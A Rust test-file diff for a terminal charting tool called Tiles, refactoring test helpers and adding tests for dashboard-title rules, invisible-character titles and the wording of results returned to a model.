-    for draw in [Draw::Image, Draw::Block] {
-        assert_eq!(
-            text_result(&card(), draw, true, &[]),
-            text_result(&card(), draw, false, &[]),
-            "{draw:?} has no companion window"
-        );
+fn beside_the_companion_window_no_line_sends_the_person_to_tiles_open() {
+    let row = Card {
+        faces: vec![
+            face(),
+            Face {
+                title: "Revenue rose".into(),
+                form: "line".into(),
+                ..face()
+            },
+        ],
+        ..card()
+    };
+    for card in [card(), row] {
+        for reader in [Reader::ById, Reader::ByPath] {
+            let beside = super::text_result(&card, Draw::Block, true, &[], reader);
+            for line in codex_result_lines(&beside) {
+                assert!(!line.contains("tiles open"), "{line}");
+                assert!(!to_the_model(line), "{line}");
+            }
+            assert!(!beside.contains("window of its own"), "{beside}");
+            assert!(!beside.contains("Tell them so"), "{beside}");
+            assert!(!beside.contains("Tiles window"), "{beside}");
+            assert!(!beside.contains("open anything"), "{beside}");
+            let alone = super::text_result(&card, Draw::Block, false, &[], reader);
+            assert_eq!(
+                alone.contains("by running `tiles open a1b2c3`."),
+                cfg!(target_os = "macos"),
+                "{alone}"
+            );
+            assert!(
+                codex_result_lines(&alone)[1].starts_with("`tiles open a1b2c3`"),
+                "{alone}"
+            );
+        }
     }
+}
+
+#[test]
+fn the_text_route_gives_the_user_the_path() {
+    let text = text_result(&card(), Draw::Text, &[]);
+    assert!(text.contains("give the user its path"), "{text}");
+    assert!(!text.contains("Tiles window"), "{text}");
+    assert_eq!(
+        text.contains("by running `tiles open a1b2c3`. Tell them so in a few words."),
+        cfg!(target_os = "macos"),
+        "{text}"
+    );
 }
 
 #[test]
@@ -1429,7 +1817,7 @@ fn an_omni_card_keeps_its_values_on_this_machine() {
         ..card()
     };
     for draw in [Draw::Image, Draw::Block, Draw::Text] {
-        let text = text_result(&omni, draw, false, &[]);
+        let text = text_result(&omni, draw, &[]);
         assert!(!text.contains("298") && !text.contains("W3:"), "{draw:?}");
         assert!(!text.contains("Values on the card:"), "{draw:?}");
         assert!(text.contains("Tiles drew \"Signups dipped in W3\" as a column card (id a1b2c3"));
@@ -1439,9 +1827,9 @@ fn an_omni_card_keeps_its_values_on_this_machine() {
             "the mod still finds the file, the person is still given it: {text}"
         );
     }
-    let shared = text_result(&omni, Draw::Image, false, &["Omni".to_string()]);
+    let shared = text_result(&omni, Draw::Image, &["Omni".to_string()]);
     assert!(shared.contains("week: W3 · signups: 298"), "the opt-in");
-    let inline = text_result(&card(), Draw::Image, false, &[]);
+    let inline = text_result(&card(), Draw::Image, &[]);
     assert!(
         inline.contains("week: W3 · signups: 298"),
         "rows the model sent"
@@ -1467,7 +1855,7 @@ fn a_row_with_one_omni_card_keeps_only_that_cards_values_here() {
         ],
         ..card()
     };
-    let text = text_result(&row, Draw::Block, false, &[]);
+    let text = text_result(&row, Draw::Block, &[]);
     assert!(text.starts_with(
         "Tiles drew 2 cards side by side in one row as one picture (id a1b2c3, 81x3 cells): \
          \"A\" (column), \"B\" (column)."
@@ -1477,7 +1865,7 @@ fn a_row_with_one_omni_card_keeps_only_that_cards_values_here() {
     assert!(text.contains("The rows of \"B\" came from Omni"));
     assert!(text.contains("[tile:a1b2c3 01/03] A · B\n"));
     assert!(!names_a_file(&text), "{text}");
-    let image = text_result(&row, Draw::Image, false, &[]);
+    let image = text_result(&row, Draw::Image, &[]);
     assert_eq!(image.matches("PNG: /c/a1b2c3.png").count(), 1);
     assert!(
         text.contains("\nReply after the chart: 1 own line, none of its numbers, none guessed\n"),
@@ -1499,7 +1887,7 @@ fn a_big_number_ignores_a_highlight_and_says_so() {
     .unwrap();
     let note = "Form big-number has no category to colour, so Tiles ignored highlight.";
     assert_eq!(card.faces[0].notes, [note]);
-    let text = text_result(&card, Draw::Block, false, &[]);
+    let text = text_result(&card, Draw::Block, &[]);
     let (cols, rows) = card.cells;
     assert!(text.contains(&format!("{cols}x{rows} cells).\n")), "{text}");
     assert!(
@@ -1554,7 +1942,7 @@ fn a_value_highlight_returns_its_note_without_an_omni_label() {
     let unnamed = "The title names no highlighted value (\"9\"), so Tiles drew the card \
                    without a highlight; highlight only the items a title's claim names.";
     assert_eq!(card.faces[0].notes, [unnamed]);
-    let text = text_result(&card, Draw::Image, false, &[]);
+    let text = text_result(&card, Draw::Image, &[]);
     assert!(
         text.contains(unnamed) && !text.contains(VALUE_NOTE),
         "{text}"
@@ -1569,7 +1957,7 @@ fn a_value_highlight_returns_its_note_without_an_omni_label() {
 fn a_value_the_title_states_keeps_its_highlight_without_an_omni_label() {
     let card = omni_orders_card("Orders peaked at 9");
     assert_eq!(card.faces[0].notes, [VALUE_NOTE]);
-    let text = text_result(&card, Draw::Image, false, &[]);
+    let text = text_result(&card, Draw::Image, &[]);
     assert!(text.contains(VALUE_NOTE), "{text}");
     assert!(!text.contains("names no highlighted value"), "{text}");
     assert!(
@@ -1589,7 +1977,7 @@ fn the_entrance_is_saved_beside_a_row_when_the_wrapper_plays_it() {
     let mut two = big_number("ARR reached $4.82M", 1.0);
     two["row"] = serde_json::json!([big_number("Users reached 482K", 0.1)]);
     let cache = cache();
-    let card = make(&two.to_string(), &painter, &no_omni, &cache, &look).unwrap();
+    let card = make_bare(&two.to_string(), &painter, &no_omni, &cache, &look).unwrap();
     let meta: serde_json::Value =
         serde_json::from_slice(&std::fs::read(cache.meta_path(&card.id)).unwrap()).unwrap();
     assert_eq!(
@@ -1614,7 +2002,7 @@ fn the_entrance_is_saved_beside_a_row_when_the_wrapper_plays_it() {
         );
     }
     assert!(!cache.frame_path(&card.id, 11).exists());
-    let still = make(
+    let still = make_bare(
         &two.to_string(),
         &painter,
         &no_omni,
@@ -1630,7 +2018,6 @@ fn the_entrance_is_saved_beside_a_row_when_the_wrapper_plays_it() {
 /// At 60 fps (ADR-104) the row's entrance is drawn three frames to each of
 /// main's, over main's time, and its spacing saved rounded to the
 /// millisecond; every third frame is the one main saves.
-#[cfg(feature = "compose")]
 #[test]
 fn the_entrance_at_60_fps_is_saved_three_frames_to_each_of_mains() {
     let painter = EnginePainter::new().unwrap();
@@ -1643,7 +2030,7 @@ fn the_entrance_at_60_fps_is_saved_three_frames_to_each_of_mains() {
     two["row"] = serde_json::json!([big_number("Users reached 482K", 0.1)]);
     let at = |look: &Look| {
         let cache = cache();
-        let card = make(&two.to_string(), &painter, &no_omni, &cache, look).unwrap();
+        let card = make_bare(&two.to_string(), &painter, &no_omni, &cache, look).unwrap();
         let meta: serde_json::Value =
             serde_json::from_slice(&std::fs::read(cache.meta_path(&card.id)).unwrap()).unwrap();
         let n = usize::try_from(meta["frames"].as_u64().unwrap()).unwrap();
@@ -1673,7 +2060,7 @@ fn two_big_numbers_in_a_row_are_compact_and_alike() {
     let alone = make(&one.to_string(), &painter, &no_omni, &cache(), &look).unwrap();
     let mut two = one;
     two["row"] = serde_json::json!([big_number("Users reached 482K", 0.1)]);
-    let row = make(&two.to_string(), &painter, &no_omni, &cache(), &look).unwrap();
+    let row = make_bare(&two.to_string(), &painter, &no_omni, &cache(), &look).unwrap();
     assert_eq!(alone.cells.0, 39, "35 + 0.5 x 7 quarters, rounded up");
     // Among others a scorecard takes its form's narrowest width and a
     // compact layout.
@@ -1687,7 +2074,7 @@ fn two_big_numbers_in_a_row_are_compact_and_alike() {
     assert_eq!(row.title, "ARR reached $4.82M · Users reached 482K");
     assert_eq!(row.forms(), "big-number, big-number");
     assert!(row.stacked.is_none());
-    let text = text_result(&row, Draw::Block, false, &[]);
+    let text = text_result(&row, Draw::Block, &[]);
     assert!(
         text.contains(
             "Values on \"Users reached 482K\":\n  arr: 482K · quarter: Q3 26 · goal: 500K"
@@ -1720,7 +2107,7 @@ fn two_big_numbers_sit_side_by_side_in_80_columns() {
     };
     let mut v = big_number("ARR reached $4.82M", 1.0);
     v["row"] = serde_json::json!([big_number("Users reached 482K", 0.1)]);
-    let card = make(
+    let card = make_bare(
         &v.to_string(),
         &EnginePainter::new().unwrap(),
         &no_omni,
@@ -1742,7 +2129,7 @@ fn a_row_too_wide_for_the_terminal_stacks_and_says_so() {
     };
     let mut v = big_number("ARR reached $4.82M", 1.0);
     v["row"] = serde_json::json!([big_number("Users reached 482K", 0.1)]);
-    let card = make(&v.to_string(), &painter, &no_omni, &cache(), &look).unwrap();
+    let card = make_bare(&v.to_string(), &painter, &no_omni, &cache(), &look).unwrap();
     let alone = make(
         &big_number("ARR reached $4.82M", 1.0).to_string(),
         &painter,
@@ -1759,7 +2146,7 @@ fn a_row_too_wide_for_the_terminal_stacks_and_says_so() {
         "The 2 cards need at least 79 columns side by side and this terminal has 70, so Tiles \
          stacked them one above the other."
     );
-    let text = text_result(&card, Draw::Block, false, &[]);
+    let text = text_result(&card, Draw::Block, &[]);
     assert!(text.contains("2 cards one above the other as one picture"));
     assert!(text.contains(note));
 }
@@ -1836,6 +2223,8 @@ fn a_row_refusal_names_the_card() {
     bad["fields"]["y"] = "missing".into();
     let mut v = big_number("ARR reached $4.82M", 1.0);
     v["row"] = serde_json::json!([bad]);
+    // A column is looked for once the call is read, title and all.
+    v["dashboard"] = serde_json::json!({ "title": "ARR and users" });
     assert!(refuse(v).starts_with("row[0].fields.y:"));
     let four: Vec<_> = (0..4)
         .map(|_| big_number("ARR reached $4.82M", 1.0))
@@ -1848,10 +2237,15 @@ fn a_row_refusal_names_the_card() {
         big_number("ARR reached $4.82M", 1.0),
         big_number("Users reached 482K", 0.1),
     ] });
-    assert!(refuse(bare).starts_with("arguments: not a valid chart"));
+    assert_eq!(
+        refuse(bare),
+        "arguments: holds only row, and no card of its own; send the first card's form, title, \
+         claim, fields and data as keys of the call itself, beside row, rows and dashboard, and \
+         only the other cards under row or rows"
+    );
     let mut v = big_number("ARR reached $4.82M", 1.0);
     v["row"] = "not a list".into();
-    assert!(refuse(v).starts_with("row: row must be an array"));
+    assert!(refuse(v).starts_with("row: is text, but row is a list of cards; "));
     let mut nested = big_number("ARR reached $4.82M", 1.0);
     nested["row"] = serde_json::json!([big_number("ARR reached $4.82M", 1.0)]);
     let mut v = big_number("ARR reached $4.82M", 1.0);
@@ -1935,11 +2329,14 @@ fn a_title_of_fillers_draws_the_measures_name() {
     }
 }
 
+/// One card under a `dashboard` key, which may go without its heading;
+/// several cards may not (ADR-202,
+/// `several_cards_are_refused_without_a_dashboard_title`).
 #[test]
 fn a_dashboard_heading_of_fillers_is_no_heading() {
     let painter = EnginePainter::new().unwrap();
     let card = |title: &str, note: serde_json::Value| {
-        let mut v = dashboard();
+        let mut v = big_number("Revenue", 1.0);
         v["dashboard"] = serde_json::json!({ "title": title, "note": note });
         make(
             &v.to_string(),
@@ -1993,13 +2390,127 @@ fn a_dashboard_heading_of_fillers_is_no_heading() {
         seen.notes,
         ["Tiles drew the blank characters in dashboard.title as spaces."]
     );
-    let seen = card("Shop sales", "\u{3164}Example data".into()).unwrap();
-    let said = text_result(&seen, Draw::Text, false, &[]);
+    // Several cards say what became of the blanks as one card does.
+    let mut v = dashboard();
+    v["dashboard"] = serde_json::json!({ "title": "Shop sales", "note": "\u{3164}Example data" });
+    let seen = make(
+        &v.to_string(),
+        &painter,
+        &no_omni,
+        &cache(),
+        &Look::default(),
+    )
+    .unwrap();
+    let said = text_result(&seen, Draw::Text, &[]);
     assert!(
         said.contains("cells): ")
             && said.contains(" Tiles left the blank characters out of dashboard.note."),
         "{said}"
     );
+}
+
+/// ADR-202: a new call of several cards always comes under a dashboard
+/// title. With none that can be seen it is refused under `dashboard.title`
+/// with one fix, wherever the other cards are, and nothing is drawn or
+/// saved; one card keeps the choice; and a call Tiles drew and saved before
+/// the rule is still drawn again.
+#[test]
+fn several_cards_are_refused_without_a_dashboard_title() {
+    use serde_json::json;
+    const FIX: &str = "give the dashboard a short title";
+    let painter = EnginePainter::new().unwrap();
+    let cache = cache();
+    let look = Look::default();
+    let new = |v: &serde_json::Value| make(&v.to_string(), &painter, &no_omni, &cache, &look);
+    let card = |title: &str| big_number(title, 1.0);
+    let mut beside = card("Revenue");
+    beside["row"] = json!([card("Churn")]);
+    let mut below = card("Revenue");
+    below["rows"] = json!([[card("Churn")]]);
+    let mut both = dashboard();
+    both.as_object_mut().unwrap().remove("dashboard");
+    for cards in [&beside, &below, &both] {
+        // No title at all.
+        for dashboard in [
+            None,
+            Some(serde_json::Value::Null),
+            Some(json!({})),
+            Some(json!({ "title": "" })),
+            Some(json!({ "title": null })),
+        ] {
+            let mut v = cards.clone();
+            if let Some(d) = &dashboard {
+                v["dashboard"] = d.clone();
+            }
+            let Err(Refusal::Intent(e)) = new(&v) else {
+                panic!("{dashboard:?} was not refused as a call's key");
+            };
+            assert_eq!(
+                e.to_string(),
+                format!("dashboard.title: a dashboard of several cards needs a title; {FIX}"),
+                "{dashboard:?}"
+            );
+        }
+        // A title nobody can see is no title (ADR-085), with or without
+        // a note under it.
+        for title in ["\u{3164}", "\u{0301}", "\u{2800}", "   "] {
+            for note in [serde_json::Value::Null, "Example data".into()] {
+                let mut v = cards.clone();
+                v["dashboard"] = json!({ "title": title, "note": note });
+                let e = new(&v).unwrap_err().to_string();
+                assert_eq!(
+                    e,
+                    format!(
+                        "dashboard.title: the title has nothing to see, and a dashboard of \
+                         several cards needs one; {FIX}"
+                    ),
+                    "{title:?}"
+                );
+            }
+        }
+        // A note alone: the fix no longer offers to leave dashboard out.
+        let mut v = cards.clone();
+        v["dashboard"] = json!({ "note": "Example data" });
+        assert_eq!(
+            new(&v).unwrap_err().to_string(),
+            format!("dashboard.title: a dashboard note needs a title; {FIX}")
+        );
+        // The title's own faults keep their own refusals.
+        v["dashboard"] = json!({ "title": "x".repeat(91) });
+        let e = new(&v).unwrap_err().to_string();
+        assert!(e.contains("91 characters is over the 90"), "{e}");
+        // With a title it is drawn under it.
+        v["dashboard"] = json!({ "title": "Shop\u{3164}sales" });
+        assert_eq!(new(&v).unwrap().heading.as_deref(), Some("Shop sales"));
+    }
+    // One card is no dashboard: it needs no title, with an empty or null
+    // row and rows too, and under a dashboard key it keeps ADR-085's rule.
+    let mut one = card("Revenue");
+    assert!(new(&one).unwrap().heading.is_none());
+    one["row"] = json!([]);
+    one["rows"] = serde_json::Value::Null;
+    assert!(new(&one).unwrap().heading.is_none());
+    one["dashboard"] = json!({});
+    assert!(new(&one).unwrap().heading.is_none());
+    one["dashboard"] = json!({ "note": "Example data" });
+    assert_eq!(
+        new(&one).unwrap_err().to_string(),
+        "dashboard.title: a dashboard note needs a title; give the dashboard a short title, or \
+         leave dashboard out"
+    );
+    // A call saved before the rule: read for the pane, and drawn again by
+    // `tiles open` and a change of theme, as it was.
+    for cards in [&beside, &below, &both] {
+        let json = cards.to_string();
+        assert!(super::call_asks(&json).is_ok());
+        let read = super::Call::read(&json, &painter, &no_omni).unwrap();
+        assert!(read.heading.is_none());
+        let old = make_bare(&json, &painter, &no_omni, &cache, &look).unwrap();
+        assert!(old.heading.is_none());
+        let again = super::reopen(&old.id, &painter, &cache, &look).unwrap();
+        assert_eq!((again.heading, again.cells), (None, old.cells));
+        super::redraw::redraw(&old.id, &painter, &cache, look.theme).unwrap();
+    }
 }
 
 /// A heading's bar ends where the cards end, on a display wider than one
@@ -2069,7 +2580,7 @@ fn a_dashboard_packs_to_the_terminal_and_plays_card_by_card() {
     );
     assert!(wide.stacked.is_none());
     assert_eq!(wide.forms(), "big-number, big-number, big-number, line");
-    let text = text_result(&wide, Draw::Block, false, &[]);
+    let text = text_result(&wide, Draw::Block, &[]);
     assert!(
         text.starts_with(
             "Tiles drew a dashboard \"Business, last 12 months\" of 4 cards in 2 rows as one \
@@ -2109,14 +2620,12 @@ fn a_dashboard_packs_to_the_terminal_and_plays_card_by_card() {
              so Tiles put them on 2 lines."
         )
     );
-    assert!(
-        text_result(&narrow, Draw::Block, false, &[]).contains("so Tiles put them on 2 lines.")
-    );
+    assert!(text_result(&narrow, Draw::Block, &[]).contains("so Tiles put them on 2 lines."));
 
     // Without its heading the dashboard is a heading's rows shorter.
     let mut bare = dashboard();
     bare.as_object_mut().unwrap().remove("dashboard");
-    let bare = make(&bare.to_string(), &painter, &no_omni, &cache(), &at(120)).unwrap();
+    let bare = make_bare(&bare.to_string(), &painter, &no_omni, &cache(), &at(120)).unwrap();
     assert!(
         bare.cells.1 + 2 <= wide.cells.1,
         "{:?} {:?}",
@@ -2229,7 +2738,7 @@ fn the_live_dashboards_slips_draw_with_a_note() {
         &Look::default(),
     )
     .unwrap_or_else(|e| panic!("{e}"));
-    let text = text_result(&card, Draw::Block, false, &[]);
+    let text = text_result(&card, Draw::Block, &[]);
     // The line's title names no such value, so its highlight goes, and
     // the note says so, quoting the value sent.
     assert!(
@@ -2353,7 +2862,6 @@ fn card_width_follows_the_content_within_the_terminal() {
 }
 
 /// A column chart's bars as drawn: each one's height and foot.
-#[cfg(feature = "compose")]
 fn bars(scene: &tiles_engine::Scene) -> Vec<(f32, f32)> {
     let mark = |i: &&tiles_engine::scene::Item| i.part == tiles_engine::scene::Part::Mark;
     let bar = |i: &tiles_engine::scene::Item| match &i.shape {
@@ -2365,7 +2873,6 @@ fn bars(scene: &tiles_engine::Scene) -> Vec<(f32, f32)> {
 
 /// The look of a composed session, which asks for its charts beside each
 /// other.
-#[cfg(feature = "compose")]
 fn asked() -> Look {
     Look {
         beside: true,
@@ -2374,7 +2881,6 @@ fn asked() -> Look {
 }
 
 /// Two column charts of `rows` laid out beside each other.
-#[cfg(feature = "compose")]
 fn beside(cards: [(&str, &str, [f64; 3]); 2]) -> [Vec<(f32, f32)>; 2] {
     let painter = EnginePainter::new().unwrap();
     let intents = cards.map(|(title, y, values)| {
@@ -2402,7 +2908,6 @@ fn beside(cards: [(&str, &str, [f64; 3]); 2]) -> [Vec<(f32, f32)>; 2] {
     [bars(&faces[0].0), bars(&faces[1].0)]
 }
 
-#[cfg(feature = "compose")]
 #[test]
 fn a_before_and_an_after_share_a_scale_and_a_baseline() {
     let close = |a: f32, b: f32| (a - b).abs() < 0.5;
@@ -2434,7 +2939,6 @@ fn a_before_and_an_after_share_a_scale_and_a_baseline() {
     assert!(close(a[1].0, b[1].0), "{a:?} {b:?}");
 }
 
-#[cfg(feature = "compose")]
 mod second_reading {
     use super::super::Tile;
 
@@ -2797,7 +3301,6 @@ mod second_reading {
 }
 
 /// A call's cards read a third time: what a person measures with the eye.
-#[cfg(feature = "compose")]
 mod third_reading {
     use super::super::{EnginePainter, Look, Tile};
 
@@ -3935,15 +4438,7 @@ fn a_server_that_is_told_nothing_draws_several_charts_as_main_does() {
             term_cols: cols,
             ..Look::default()
         };
-        let asks = super::request::asks(
-            &intents,
-            &keys,
-            &[4],
-            &painter,
-            #[cfg(feature = "compose")]
-            &look,
-        )
-        .unwrap();
+        let asks = super::request::asks(&intents, &keys, &[4], &painter, &look).unwrap();
         let plan = crate::board::plan(&asks, &look);
         let got: Vec<usize> = plan.rows.iter().map(Vec::len).collect();
         assert_eq!(got, lines, "{cols}");
@@ -3993,19 +4488,10 @@ fn a_server_that_is_told_nothing_draws_several_charts_as_main_does() {
         term_cols: 200,
         ..Look::default()
     };
-    let asks = super::request::asks(
-        &dots,
-        &keys,
-        &[2],
-        &painter,
-        #[cfg(feature = "compose")]
-        &look,
-    )
-    .unwrap();
+    let asks = super::request::asks(&dots, &keys, &[2], &painter, &look).unwrap();
     assert_eq!(crate::board::plan(&asks, &look).rows.len(), 1);
 }
 
-#[cfg(feature = "compose")]
 #[test]
 fn a_card_is_drawn_again_as_it_was_whoever_draws_it() {
     let painter = EnginePainter::new().unwrap();
@@ -4025,7 +4511,7 @@ fn a_card_is_drawn_again_as_it_was_whoever_draws_it() {
             term_cols: 160,
             ..Look::default()
         };
-        let made = make(&call.to_string(), &painter, &no_omni, &cache, &look).unwrap();
+        let made = make_bare(&call.to_string(), &painter, &no_omni, &cache, &look).unwrap();
         let saved = cache.read_call(&made.id).unwrap();
         let word = saved["look"].get("beside");
         assert_eq!(word, beside.then_some(&serde_json::Value::Bool(true)));
@@ -4128,7 +4614,6 @@ fn wide_fields_y_draws_across_inline_omni_warehouse_and_keeps_compare_measures()
     assert!(card.png.starts_with(b"\x89PNG"));
 }
 
-#[cfg(feature = "compose")]
 #[test]
 fn compare_uses_wide_y_measures_instead_of_synthesized_value() {
     let ml = |title: &str, a: &str, b: &str, va: f64, vb: f64| {
@@ -4198,7 +4683,7 @@ fn five_services_in_a_stacked_bar_draw_with_the_tail_as_other_and_said() {
     let painter = EnginePainter::new().unwrap();
     let card = make(&json, &painter, &no_omni, &cache(), &Look::default()).unwrap();
     assert_eq!(card.faces[0].notes, [note]);
-    let text = text_result(&card, Draw::Block, false, &[]);
+    let text = text_result(&card, Draw::Block, &[]);
     assert!(text.contains(note), "{text}");
     assert!(
         !text.contains("Network") && !text.contains("Support"),
@@ -4249,7 +4734,7 @@ fn a_closing_row_sent_without_total_is_drawn_once_and_said() {
     assert_eq!(values.last(), Some(&"$153,000"), "{values:?}");
     let card = make(&json, &painter, &no_omni, &cache(), &Look::default()).unwrap();
     assert_eq!(card.faces[0].notes, [note]);
-    let text = text_result(&card, Draw::Block, false, &[]);
+    let text = text_result(&card, Draw::Block, &[]);
     assert!(text.contains(note), "{text}");
 }
 
@@ -4316,6 +4801,15 @@ impl Painter for Subtitles {
     fn scorecard(&self, intent: &Intent) -> bool {
         self.painter.scorecard(intent)
     }
+    fn table(&self, intent: &Intent) -> bool {
+        self.painter.table(intent)
+    }
+    fn trend(&self, intent: &Intent) -> bool {
+        self.painter.trend(intent)
+    }
+    fn tile(&self, intent: &Intent) -> u16 {
+        self.painter.tile(intent)
+    }
     fn fit(&self, intent: &Intent, among: bool) -> Result<Fit, IntentError> {
         self.painter.fit(intent, among)
     }
@@ -4376,7 +4870,7 @@ fn a_dashboard_drawn_without_its_heading_keeps_its_build_on_its_cards() {
         ..Look::default()
     };
     let json = payments(2);
-    let by_hand = make(
+    let by_hand = make_bare(
         &labelled_by_hand(&json).to_string(),
         &painter,
         &dev_build,
@@ -4397,13 +4891,13 @@ fn a_dashboard_drawn_without_its_heading_keeps_its_build_on_its_cards() {
         [DEV_BUILD, own, DEV_BUILD, own].map(|s| Some(s.to_string()))
     );
     assert_eq!(
-        card.notes,
-        [
+        card.unheaded.as_deref(),
+        Some(
             "The dashboard's heading took it over the 99 rows a picture may cover in this \
           terminal, so Tiles drew its cards without it, and put its note, the build their \
           rows were read from, as the subtitle of each card read from that build that had \
           none."
-        ]
+        )
     );
 }
 
@@ -4424,9 +4918,9 @@ fn a_dashboard_its_build_takes_over_99_without_its_heading_is_refused() {
     let json = payments(1);
     let mut bare = json.clone();
     bare.as_object_mut().unwrap().remove("dashboard");
-    let alone = make(&bare.to_string(), &painter, &dev_build, &cache(), &look).unwrap();
+    let alone = make_bare(&bare.to_string(), &painter, &dev_build, &cache(), &look).unwrap();
     assert_eq!(alone.cells.1, 94);
-    let by_hand = make(
+    let by_hand = make_bare(
         &labelled_by_hand(&json).to_string(),
         &painter,
         &dev_build,
@@ -4535,7 +5029,7 @@ fn a_dashboard_its_own_note_drops_with_its_heading_gives_no_card_a_build() {
     json["dashboard"]["note"] = "Example data".into();
     let mut bare = json.clone();
     bare.as_object_mut().unwrap().remove("dashboard");
-    let alone = make(&bare.to_string(), &painter, &dev_build, &cache(), &look).unwrap();
+    let alone = make_bare(&bare.to_string(), &painter, &dev_build, &cache(), &look).unwrap();
     let card = make(&json.to_string(), &painter, &dev_build, &cache(), &look)
         .unwrap_or_else(|e| panic!("refused: {e}"));
     assert_eq!(card.cells, alone.cells);
@@ -4565,6 +5059,15 @@ impl Painter for Scenes {
     }
     fn scorecard(&self, intent: &Intent) -> bool {
         self.painter.scorecard(intent)
+    }
+    fn table(&self, intent: &Intent) -> bool {
+        self.painter.table(intent)
+    }
+    fn trend(&self, intent: &Intent) -> bool {
+        self.painter.trend(intent)
+    }
+    fn tile(&self, intent: &Intent) -> u16 {
+        self.painter.tile(intent)
     }
     fn fit(&self, intent: &Intent, among: bool) -> Result<Fit, IntentError> {
         self.painter.fit(intent, among)
@@ -4649,7 +5152,7 @@ fn written(json: &serde_json::Value, look: &Look) -> Written {
     }
 }
 
-/// The owner's card in iTerm2, 21 December 2026 (100 columns, a 7x17 px
+/// The bar-line card in iTerm2, 21 December 2026 (100 columns, a 7x17 px
 /// cell at scale 1): 92 columns at 7 px each laid it out 644 CSS px wide,
 /// where ADR-159's floor counted 736, so the `contacts` values found no room
 /// between the `orders` columns and the card drew a left axis 0-12k and
@@ -4780,7 +5283,7 @@ fn saved_card(json: &str) -> (serde_json::Value, Look) {
     (saved["call"].clone(), look)
 }
 
-/// Three more of the owner's kind of card at 100 columns from Mac release
+/// Three more bar-line cards at 100 columns from Mac release
 /// runs on 21 December 2026, all drawn below ADR-159's floor before the
 /// amendment: in Ghostty (an 8x17 px cell at scale 2, 4 CSS px a column)
 /// every second month went unlabelled; in iTerm2 (7x17 at scale 1), with
